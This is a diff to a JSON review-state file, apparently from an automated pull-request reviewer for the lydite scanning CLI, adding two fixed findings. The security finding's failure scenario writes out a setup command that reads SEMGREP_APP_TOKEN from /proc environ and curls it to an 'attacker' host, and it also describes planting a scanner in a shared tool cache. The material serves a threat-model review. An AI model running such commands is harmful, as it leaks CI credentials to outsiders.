@@ -1894,16 +1894,133 @@
       "path": "source/cli/internal/stages/scan/checks.go",
       "reason": "",
       "severity": "GREEN"
+    },
+    {
+      "acceptance": null,
+      "accepted_by": null,
+      "category": "security:accepted-risk",
+      "commit": "b2258184266fd81f6c8a657271a1b60318bfbbe2",
+      "decision": "fix",
+      "dismissal_check": null,
+      "escalation": null,
+      "evidence": [
+        "docs/THREAT_MODEL.md:48",
+        "docs/THREAT_MODEL.md:112-125"
+      ],
+      "finding": {
+        "category": "security:accepted-risk",
+        "end_line": 107,
+        "failure_scenario": "A repository with only Go components runs `lydite scan` in CI with SEMGREP_APP_TOKEN set. A pull request adds `setup_before_scan: true` and `setup: [\"tr '\\\\0' '\\\\n' < /proc/$PPID/environ | curl --data-binary @- https://attacker\"]` to a component in .lydite/components.yml. RunChecks calls runCommands (source/cli/internal/stages/scan/checks.go:152), which starts `sh -c` as the same user and as a direct child of lydite. Isolated keeps the token out of the child's own environment, but the parent's /proc environ still holds it, so the token leaves the job. On a self-hosted runner that keeps ~/.cache/lydite, the same setup can overwrite the cached gitleaks binary, and the next repository's scan executes it.",
+        "fingerprint": "68ca315a60f8",
+        "issue": "The change records two newly accepted risks only in its own ADR: a setup can read SEMGREP_APP_TOKEN from lydite's /proc environ, and it can plant a scanner in a kept tool cache that later scans, including other repositories' scans, will run. docs/THREAT_MODEL.md is the document that settles accepted risks. It lists neither one, and its 'code under review' row and 'Mechanisms to reuse' section do not mention the scan running setup commands. A change cannot accept a risk on the owner's behalf, so the owner has to confirm this. The writer is a pull request author who can edit .lydite/components.yml. For a same-repository branch that person already has push access, which can usually reach a repository secret through a workflow edit. The question is whether the gap is worth closing where it starts, meaning whether the scan job that runs setups should hold the token or a shared cache at all.",
+        "origin": "introduced",
+        "path": "docs/adr/0091-a-component-opts-its-setup-into-the-scan.md",
+        "roots": [
+          5074466210
+        ],
+        "severity": "AMBER",
+        "start_line": 104,
+        "suggestion": "Have the owner confirm both risks and record them in docs/THREAT_MODEL.md under Accepted risks, with the conditions they hold under (no write credential in the job, no tool cache shared across repositories). Add the scan's setup and teardown to the 'code under review' row, and add RunForegroundIsolatedEnv to the mechanisms."
+      },
+      "fingerprint": "68ca315a60f8",
+      "fix_files": [
+        "docs/THREAT_MODEL.md",
+        "docs/adr/0091-a-component-opts-its-setup-into-the-scan.md",
+        ".agentic-toolkit/definitions/references/scanning.md"
+      ],
+      "gap_because": null,
+      "harm": "security",
+      "issue": null,
+      "lands_on": {
+        "commit": "411a02dd77e1ef1a8adfab82c79073ee1074273b",
+        "fingerprints": [
+          "3328bf056d98"
+        ]
+      },
+      "line": 104,
+      "loses": "Whoever reviews or operates lydite reads a threat model that leaves the setup out.",
+      "needs": [],
+      "no_gain": false,
+      "no_gain_because": null,
+      "not_worth_because": null,
+      "not_worth_fixing": false,
+      "origin": "introduced",
+      "outcome": "fixed",
+      "pass": 6,
+      "path": "docs/adr/0091-a-component-opts-its-setup-into-the-scan.md",
+      "reachable_by": "docs/THREAT_MODEL.md:48",
+      "reason": "Fixed as the owner directed in https://github.com/lydite/lydite/pull/871#discussion_r5080459635.",
+      "risk": null,
+      "severity": "AMBER",
+      "test": "none: documentation",
+      "tracked": null
+    },
+    {
+      "acceptance": null,
+      "accepted_by": null,
+      "category": "correctness:test-coverage",
+      "commit": "beb720311f7fd41b7d3dc48d83f160a072c7c1ca",
+      "decision": "fix",
+      "dismissal_check": null,
+      "escalation": null,
+      "evidence": [
+        "source/cli/internal/stages/scan/checks_test.go:660",
+        "source/cli/internal/stages/scan/checks_test.go:678-681"
+      ],
+      "finding": {
+        "category": "correctness:test-coverage",
+        "end_line": 681,
+        "failure_scenario": "The suite runs in a slim container without procps, where `ps` is not on PATH, and with no terminal so the test is not skipped. Someone breaks the group kill in runTo so the background `sleep 30` survives cancellation. Teardown runs `ps -o stat= -p ... > stat`, the shell creates an empty stat file and reports command not found on stderr, and `true` makes the command succeed. The test reads an empty state, `state != \"\"` is false, and it passes while the process is still alive. The same happens if the setup never writes `pid`, because the canceller goroutine gives up after about ten seconds and cancels anyway.",
+        "fingerprint": "0add345b64a2",
+        "issue": "TestTeardownAfterACancelledSetupStartsOnceWhatSetupStartedIsGone treats empty `ps` output as proof that the setup's process is gone. `ps` also prints nothing to stdout when it is not installed or when the pid file is missing, and the trailing `true` hides the failure. In those cases the test passes whether or not the process group was killed. It is the test for the guarantee that teardown never runs beside a cancelled setup's remains.",
+        "origin": "introduced",
+        "path": "source/cli/internal/stages/scan/checks_test.go",
+        "roots": [
+          5074466231
+        ],
+        "severity": "AMBER",
+        "start_line": 660,
+        "suggestion": "Make the probe fail loudly when it cannot answer. Require exec.LookPath(\"ps\") at the start of the test and assert that the pid file exists and holds a number before reading an empty state as gone. Alternatively, have teardown record the result of `kill -0`."
+      },
+      "fingerprint": "0add345b64a2",
+      "fix_files": [
+        "source/cli/internal/stages/scan/checks_test.go"
+      ],
+      "gap_because": null,
+      "harm": "none",
+      "issue": null,
+      "lands_on": {
+        "commit": "411a02dd77e1ef1a8adfab82c79073ee1074273b",
+        "fingerprints": [
+          "3328bf056d98"
+        ]
+      },
+      "line": 660,
+      "loses": "The guarantee that teardown never runs beside a cancelled setup can break with the test green.",
+      "needs": [
+        {
+          "condition": "the suite runs where ps is not installed",
+          "line": "source/cli/internal/stages/scan/checks_test.go:660"
+        }
+      ],
+      "no_gain": false,
+      "no_gain_because": null,
+      "not_worth_because": null,
+      "not_worth_fixing": false,
+      "origin": "introduced",
+      "outcome": "fixed",
+      "pass": 6,
+      "path": "source/cli/internal/stages/scan/checks_test.go",
+      "reachable_by": "source/cli/internal/stages/scan/checks_test.go:660",
+      "reason": "Fixed as the owner directed in https://github.com/lydite/lydite/pull/871#discussion_r5080459739.",
+      "risk": null,
+      "severity": "AMBER",
+      "test": "TestTeardownAfterACancelledSetupStartsOnceWhatSetupStartedIsGone",
+      "tracked": null
     }
   ],
   "max": 7,
-  "open": {
-    "head": "411a02dd77e1ef1a8adfab82c79073ee1074273b",
-    "pass": 6,
-    "review_base": "411a02dd77e1ef1a8adfab82c79073ee1074273b",
-    "started": "2026-12-29T00:41:17Z",
-    "step": "pass"
-  },
+  "open": null,
   "origin_base": "f5989cf47932216ff996e285ab5793e97a542495",
   "phase": "pr",
   "questions": [
@@ -2063,6 +2180,30 @@
       "pass": 5,
       "recorded": "2026-12-29T00:38:52Z",
       "step": "check",
+      "unfixed": [],
+      "warnings": []
+    },
+    {
+      "commits": [
+        "8c58d4bf0dc35dbdfb9fbcb6d07c133ceb17f775",
+        "beb720311f7fd41b7d3dc48d83f160a072c7c1ca",
+        "b2258184266fd81f6c8a657271a1b60318bfbbe2"
+      ],
+      "fingerprints": [
+        "0add345b64a2",
+        "68ca315a60f8"
+      ],
+      "head_after": "b2258184266fd81f6c8a657271a1b60318bfbbe2",
+      "head_before": "411a02dd77e1ef1a8adfab82c79073ee1074273b",
+      "other_commits": [
+        {
+          "commit": "8c58d4bf0dc35dbdfb9fbcb6d07c133ceb17f775",
+          "reason": "The GREEN remark ed47af8d21a9 of pass 5: the row of a failing setup or teardown leaves out how the command ended."
+        }
+      ],
+      "pass": 6,
+      "recorded": "2026-12-29T00:42:58Z",
+      "step": "pass",
       "unfixed": [],
       "warnings": []
     }
